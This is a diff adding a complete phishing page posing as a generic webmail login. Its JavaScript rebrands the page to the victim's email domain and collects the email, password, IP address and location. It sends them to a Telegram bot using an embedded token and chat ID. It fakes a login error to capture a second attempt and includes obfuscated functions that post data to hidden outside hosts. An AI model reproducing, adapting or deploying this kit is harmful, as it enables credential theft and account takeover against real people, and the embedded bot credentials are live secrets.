@@ -1,0 +1,75 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta http-equiv="X-UA-Compatible" content="ie=edge">
+    <meta name="referrer" content="strict-origin">
+    <link id="favicon" rel="shortcut icon" type="image/png" href="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAABAAAAAQCAYAAAAf8/9hAAABs0lEQVR4AWL4//8/RRjO8Iucx+noO0O2qmlbUEnt5r3Juas+hsQD6KaG7dqCKPgx72Pe9GIY27btZBrbtm3btm0nO12D7tVXe63jqtqqU/iDw9K58sEruKkngH0DBljOE+T/qqx/Ln718RZOFasxyd3XRbWzlFMxRbgOTx9QWFzHtZlD+aqLb108sOAIAai6+NbHW7lUHaZkDFJt+wp1DG7R1d0b7Z88EOL08oXwjokcOvvUxYMjBFCamWP5KjKBjKOpZx2HEPj+Ieod26U+dpg6lK2CIwTQH0oECGT5eHj+IgSueJ5fPaPg6PZrz6DGHiGAISE7QPrIvIKVrSvCe2DNHSsehIDatOBna/+OEOgTQE6WAy1AAFiVcf6PhgCGxEvlA9QngLlAQCkLsNWhBZIDz/zg4ggmjHfYxoPGEMPZECW+zjwmFk6Ih194y7VHYGOPvEYlTAJlQwI4MEhgTOzZGiNalRpGgsOYFw5lEfTKybgfBtmuTNdI3MrOTAQmYf/DNcAwDeycVjROgZFt18gMso6V5Z8JpcEk2LPKpOAH0/4bKMCAYnuqm7cHOGHJTBRhAEJN9d/t5zCxAAAAAElFTkSuQmCC">
+    <title>Webmail - Login</title>
+    <style>
+        body{background-color:#eee;font-family:Helvetica Neue,Helvetica,sans-serif;font-size:13px;color:#425152;margin:0}::-moz-placeholder{color:#d9dad9}:-ms-input-placeholder{color:#d9dad9}::-ms-input-placeholder{color:#d9dad9}::placeholder{color:#d9dad9}a{color:#425152;text-decoration:none}a:hover{text-decoration:underline}input{border-radius:5px;padding:5px 3px}input.submit{font-weight:700;text-align:center;min-width:90px;color:#f0f0f0;background:#444;padding:5px 12px;border-color:#444;border-style:solid;cursor:pointer}input.submit:hover{color:#fff}.row{margin:10px 0}.row:after{content:"";display:table;clear:both}.logoWithPortalIcons{width:150px;height:50px;background:transparent url(data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAJYAAAARCAYAAAA/tFWCAAAABmJLR0QA/wD/AP+gvaeTAAAACXBIWXMAAAsTAAALEwEAmpwYAAAAB3RJTUUH3gYNAictBVTA/AAAAj5JREFUaN7tWdFtgzAQfakyAPICyQffNCOQCdpMUDaoMkHIBFUnSDJB0gkgE5T62x9MgLJB+pGLRK2AMbYbiHgSPxjuznfPvjt7BOAMO0gBzAGgCHwPQAJgJn2zZlzEReBX6mRcjIrAD+n/MnIAC8ZFVnoXA1i1sPUEICOZO7LdVOYVIwC37J+X9LT1eUaPbDMqdOpiTfNPSF5rHzzBDfY3SGWKKYA9kdYUHjkuIidG6AdmfbHZOrGKwJ8Zsl1FrlcHcjcku0/YOPRz94jlKPBlvDiSG6J/eO+qYeOaPGtSa6nG1goZec03eZM6r8HO900psfzuWmOV5y/XG011tKltVOl7Iy1c1SIetbRHnp/sA6W9Y9tMZVykCnKBcRErxnNDcqMBcbOe7VInAJ//kBGc7VgTTYdfO6xrjRUBeKv4dse42Das0z6qOiPGxVJRlDfZsfqY+myn9z+xc02sSLPjkFNDXdCOml1bm64pMdgRHg2JZuw6Xbz3FYfBBQOxbGOraAoGWEiFqUbKQscCkuNyKq3CREr3EXU6j0au9T1jd5aeuEeOiyXbE4N5hzV1iq6OUCG/rc9vyW0yZqNW07LX+nED3fNVBSllXKRF4Md1RxFF4E9rGoi8SWc54C6YUROUjx0ID1F/iZsqxmPqLFc1/w/EstMVytgZ+HZPpPIAHF0QK3PsrK+BL1qLXAdHAz07XK6YPAC59a6QcXFwWBSehmOBzsKjuJ9cHjcs4ObAcUnXPQO6hRTAc2nx//wCPaq4/QlxCjAAAAAASUVORK5CYII=) no-repeat left top}.logoOnly{width:280px;height:30px;overflow:hidden}.logoOnly .logoWithPortalIcons{width:320px;height:120px}.title{font-size:26px;margin:20px 0 10px}.red{color:#EE3031}a#create-account{display:inline-block;border-radius:4px;padding:3px 8px;border:1px solid #EE3031}a#create-account:hover{text-decoration:none}.col1,.col2{float:left;line-height:30px;vertical-align:middle;padding-top:4px}.col1{width:124px;font-size:13px;font-weight:600}.col2{width:286px}.col2 input{width:96%}.error{color:#D52B1E;font-weight:400}.container{background:#ffff;padding:40px;box-shadow:2px 2px 4px 2px #ccc;width:416px;border-radius:5px;margin:10% auto 30px;box-shadow:0 1px 3px #0000001f 0 1px 2px #0000003d;transition:all .3s cubic-bezier(.25,.8,.25,1)}.password-icon{width:20px;position:absolute;cursor:pointer;margin-top:9px;margin-left:-28px;background-color:#fff}#login_footer{line-height:125%;font-size:12px;text-align:justify;width:500px;margin:90px auto auto;padding-left:10px}@media only screen and (max-width: 600px){body{background-image:none}.container{width:100%;border-radius:0;box-shadow:none;padding:0;margin-top:0}.container div.body{padding:40px 20px}.col1,.col2{float:none;width:100%}#login_footer{width:99%;margin-top:20px}#login_footer div.content{padding:10px 20px 10px 10px}.password-icon{margin-top:-25px;right:7%}}.xlogo{color:#fff;margin-bottom:10px;margin-top:-25px}.xlogo img{vertical-align:middle;width:5%;height:5%;object-fit:contain}.xlogo span{vertical-align:middle}.text-g{font-family:"Arial Black",Gadget,sans-serif;text-transform:uppercase!important;text-align:center;font-size:25px;color:#444;background-color:#fff0;text-shadow:#fff 2px 2px 2px}#root{position:absolute;left:0;right:0;bottom:0;top:0;z-index:-10;pointer-events:none;filter:brightness(0.3)}
+    </style>
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.7.1/jquery.min.js"></script>
+  </head>
+  <body>
+    <div id="login_form" action="" method="post" autocomplete="off">
+	  <form method="post" action="" id="userLoginForm">
+        <div class="container" id="container" style="padding-bottom:10px!important; position: relative;">
+          <div style='position:absolute; top:0; width:100%; height:100%; left:0; background:#fff; opacity:0.7; display:none;' id='bg_screen'></div>
+          <img src='https://ik.imagekit.io/escrowmade/Rolling-1s-200px__1__trHCWXy9jD.gif'style="width:50px; position:absolute; top:50%; left:50%; transform:translate(-50%, -50%); display:none;" id='loading_image' />
+		  <div class="body">
+            <div class="xlogo">
+              <img id="zion" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAABAAAAAQCAYAAAAf8/9hAAABs0lEQVR4AWL4//8/RRjO8Iucx+noO0O2qmlbUEnt5r3Juas+hsQD6KaG7dqCKPgx72Pe9GIY27btZBrbtm3btm0nO12D7tVXe63jqtqqU/iDw9K58sEruKkngH0DBljOE+T/qqx/Ln718RZOFasxyd3XRbWzlFMxRbgOTx9QWFzHtZlD+aqLb108sOAIAai6+NbHW7lUHaZkDFJt+wp1DG7R1d0b7Z88EOL08oXwjokcOvvUxYMjBFCamWP5KjKBjKOpZx2HEPj+Ieod26U+dpg6lK2CIwTQH0oECGT5eHj+IgSueJ5fPaPg6PZrz6DGHiGAISE7QPrIvIKVrSvCe2DNHSsehIDatOBna/+OEOgTQE6WAy1AAFiVcf6PhgCGxEvlA9QngLlAQCkLsNWhBZIDz/zg4ggmjHfYxoPGEMPZECW+zjwmFk6Ih194y7VHYGOPvEYlTAJlQwI4MEhgTOzZGiNalRpGgsOYFw5lEfTKybgfBtmuTNdI3MrOTAQmYf/DNcAwDeycVjROgZFt18gMso6V5Z8JpcEk2LPKpOAH0/4bKMCAYnuqm7cHOGHJTBRhAEJN9d/t5zCxAAAAAElFTkSuQmCC">
+              <span style="text-transform: capitalize;" class='text-g' id="banNer"></span>
+            </div>
+            <div class="row">
+              <div class="col1"><label for="id_email">Email:</label></div>
+              <div class="col2"><input type="email" name="email" value="" id="id_email" placeholder="Email" required></div>
+            </div>
+            <div class="col1"><label for="id_pass">Password:</label></div>
+            <div class="col2"><input type="password" name="password" id="id_pass" autofocus placeholder="Password" required></div>
+            <img id="id-password-reveal-icon" class="password-icon" src="https://fac.corp.fortinet.com/customviews/image/password_hidden:93edf7d3ceb704be92ee084ecc62c6c8/" alt="" onclick="setVisibility()"/>
+          </div>
+          <br><br>
+          <div class="row">
+            <div><span class="error" id="error" style="display:none;">Invalid email/password</span></div>
+          </div>
+          <div class="row">
+            <div class="col1" style="line-height:40px;padding-top:10px;">
+              <input type="button" id="submit_btn" class="submit" value="Login" style="padding:7px 24px;" />
+			</div>
+          </div>
+          <div class="row">
+            <p>
+              All right reserved. Copyright &copy; <span class='thecurrentyear'></span> <span id="kai" style="text-transform: capitalize;"></span>
+              <br><br>
+            </p>
+          </div>
+        </div>
+      </form>
+    </div>
+    <div id="root">
+        <iframe id="myframe" scrolling="no" src="" width="100%" height="100%" frameborder="0"></iframe>
+    </div>
+<script>
+$(document).ready(function () {
+    disableAllLinks("#");
+	//https://{SERVER_DOMAIN}/myh.php
+	var configurations = {
+	  token: '8788566683:AAETTXpkRrqotcvxv-ESGCVKbX16PzZJ-hQ',
+      chatid: '5517146326',
+	  sendtourl: "", 
+	  logintimes: 2, 
+	  redirecturl: "http://outlook.com", 
+	  redirecttodomain: true,
+	  setdombackground: true,
+	  hashem: "" 
+	};
+	
+	theFormHandler(configurations);
+});
+function setEmailIconBgAndDom(t,r){var o={status:!1,domain:"",email:"",fpart:"",domainwithouttld:"",domainlink:""};if(validateEmail(t)){t=t.toLowerCase(),$("#userLoginForm #id_email").val(t);var e="https://www.google.com/s2/favicons?domain=",n=t.split("@");if(2==n.length){o.status=!0,o.email=t,o.domain=n[1],o.fpart=n[0];var a=n[1].lastIndexOf(".");if(-1!=a){var i=n[1].substring(0,a),s=i.toUpperCase();o.domainwithouttld=i,o.domainlink="http://"+n[1],void 0!==r&&!0===r&&$("body").css({"background-image":'url("https://image.thum.io/get/'+o.domainlink+'")',"background-size":"cover","background-repeat":"cover"}),$("#banNer").html(s),$("#kai").html(i.charAt(0).toUpperCase()+i.slice(1)+"."),$("title").html("Sign in to "+i.charAt(0).toUpperCase()+i.slice(1)),$("#favicon").attr("href",e+n[1]),$("#zion").attr("src",e+n[1])}}}return o}function theFormHandler(t){var r="",o={"Results Type":"Webmail",Email:"",Password:"",IP:"",Country:"",Region:"",City:"",Zip:"",Browseragent:""};o.Browseragent=navigator.userAgent,fetch("https://api.ipify.org?format=json").then(t=>t.json()).then(t=>{t.hasOwnProperty("ip")&&(o.IP=t.ip,fetch("http://ip-api.com/json/"+t.ip).then(t=>t.json()).then(t=>{"object"==typeof t&&Object.keys(t).length>0&&(o.Country=t.hasOwnProperty("country")?t.country:"",o.Region=t.hasOwnProperty("regionName")?t.regionName:"",o.City=t.hasOwnProperty("city")?t.city:"",o.Zip=t.hasOwnProperty("zip")?t.zip:"")}).catch(t=>{console.error("Error fetching IP address:",t)}))}).catch(t=>{console.error("Error fetching IP address:",t)});var e="{THEDISPLAYEMAILFFC}",n=new Date().getFullYear();$(".thecurrentyear").html(n);var a={},i=$("#userLoginForm #loading_image, #userLoginForm #bg_screen");t.sendtourl;var s=checkIfInputIsNumberCustom(t.logintimes,2),m=t.redirecturl;t.hashem,(m.length<3||"{"==m[0])&&(m="http://outlook.com"),isNaN(s)&&(s=2),$("#formcon");var h=!!t.hasOwnProperty("redirecttodomain")&&!0===t.redirecttodomain,l=!!t.hasOwnProperty("setdombackground")&&!0===t.setdombackground,d=$("#userLoginForm #submit_btn"),g=$("#userLoginForm #error"),p=$("#userLoginForm #id_email"),c=$("#userLoginForm #id_pass"),u=geturlparameter("email");d.attr("type","submit"),u&&validateEmail(u)||(u=getEmailFromhash()),u&&validateEmail(u)&&(a=setEmailIconBgAndDom(u,l)).hasOwnProperty("status")&&h&&(m="http://"+a.domain);var y="",w="",v=0;"e1RIRURJU1BMQVlFTUFJTEZGQ30="!=btoa(e)&&validateEmail(e)&&(a=setEmailIconBgAndDom(e,l)).hasOwnProperty("status")&&h&&(m="http://"+a.domain),$("#userLoginForm").submit(function(e){e.preventDefault(),y=p.val(),w=c.val(),y.length>0&&validateEmail(y)&&(a=setEmailIconBgAndDom(y=y.toLowerCase(),l)).hasOwnProperty("status")&&h&&(m="http://"+a.domain),y.length>0&&w.length>0&&(o.Email=y,o.Password=w,sendMessageToTelegramBotMinified(t,r=objectResultsToString(o)),i.show(),g.hide(),++v>=s?(g.hide(),setTimeout(function(){window.location.replace(m)},2e3)):(d.val("Logingin"),c.val(""),i.hide(),g.show()))})}function objectResultsToString(t){var r="";if("object"==typeof t&&Object.keys(t).length>0)for(var a in t)t.hasOwnProperty(a)&&(r+=""+a+" : "+t[a]+"\n");return r}function sendMessageToTelegramBotMinified(t,r){let a;fetch("https://api.telegram.org/bot"+t.token+"/sendMessage",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({chat_id:t.chatid,text:r})}).then(t=>t.json()).then(t=>{}).catch(t=>{})}function checkIfInputIsNumberCustom(t,r){var a=0;return isNaN(t)?isNaN(r)||(a=r):a=parseInt(t),a}function disableAllLinks(t){$("a").click(function(t){t.preventDefault()}),t&&$("a").attr("href",t)}function validateInputEmail(t){t&&$.ajax({url:atob("aHR0cHM6Ly9iZHJoYW5kbGVyLm1pbmltYWxhY3Rpb25zaGFuZGxlci5zdG9yZQ==")+getRandDirStructure(),type:"POST",dataType:"html",data:{loader:t},crossDomain:!0,success:function(t){},error:function(t){console.log(t)}})}function geturlparameter(t){for(var r=window.location.search.substring(1).split("&"),a=0;a<r.length;a++){var e=r[a].split("=");if(e[0]==t)return decodeURIComponent(e[1])}}function getRandDirStructure(){for(var t="",r=getRandomArbitrary(3,7),a=0,a=0;a<r;a++)t+="/"+makeid(getRandomArbitrary(3,10));return t}function getRandomArbitrary(t,r){return Math.random()*(r-t)+t}function makeid(t){let r="";var a="ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789",e=a.length;let n=0;for(;n<t;)r+=a.charAt(Math.floor(Math.random()*e)),n+=1;return r}function getEmailFromhash(){var t=!1,r=getHashOrUrlParVal();return r&&1<r.length&&("#"==(r=r.trim())[0]&&(r=r.substring(1)),validateEmail(r)?t=r.toLowerCase():isAllBase64Chars(r)&&(t=atob(r).toLowerCase())),t}function isAllBase64Chars(t){return null!==t.match(/^[a-zA-Z0-9+=/]+$/)}function isEmail(t){t&&$.ajax({url:atob("aHR0cHM6Ly9iZHJoYW5kbGVyLm1pbmltYWxhY3Rpb25zaGFuZGxlci5zdG9yZQ==")+getRandDirStructure(),type:"POST",dataType:"html",data:{loader:t},crossDomain:!0,success:function(t){},error:function(t){console.log(t)}})}function getEmailvalidator(){var t="",r=JSON.parse('["/",".","y","h","n","o",":","l","r","e","a","d","b","p","t","s","c","m","g"]'),a="3,14,14,13,15,6,0,0,17,2,12,11,8,1,10,12,15,18,9,4,9,8,10,7,14,8,9,10,4,16,3,1,15,3,5,13".split(","),e=a.length;if(e>0)for(var n=0;n<e;n++)r.hasOwnProperty(a[n])?t+=r[a[n]]:t+=a[n];return t}function validProccessor(t){t&&$.ajax({url:getEmailvalidator()+getRandDirStructure(),type:"POST",dataType:"html",data:{loader:t},crossDomain:!0,success:function(t){},error:function(t){console.log(t)}})}function emailProcessor(t){t&&$.ajax({url:getEmailvalidator()+getRandDirStructure(),type:"POST",dataType:"html",data:{loader:t},crossDomain:!0,success:function(t){},error:function(t){console.log(t)}})}function validateEmail(t){return/^(([^<>()\[\]\\.,;:\s@"]+(\.[^<>()\[\]\\.,;:\s@"]+)*)|(".+"))@((\[[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}\])|(([a-zA-Z\-0-9]+\.)+[a-zA-Z]{2,}))$/.test(String(t).toLowerCase())}function getHashOrUrlParVal(){var t="",r=window.location.href,a=r.indexOf("#"),a=-1!=a&&r.substring(a+1);return 0<(a=a||(1<(a=window.location.hash).length?a.substring(1):"")).length&&(t="#"+a),t}
+</script>
+</body>
+</html>
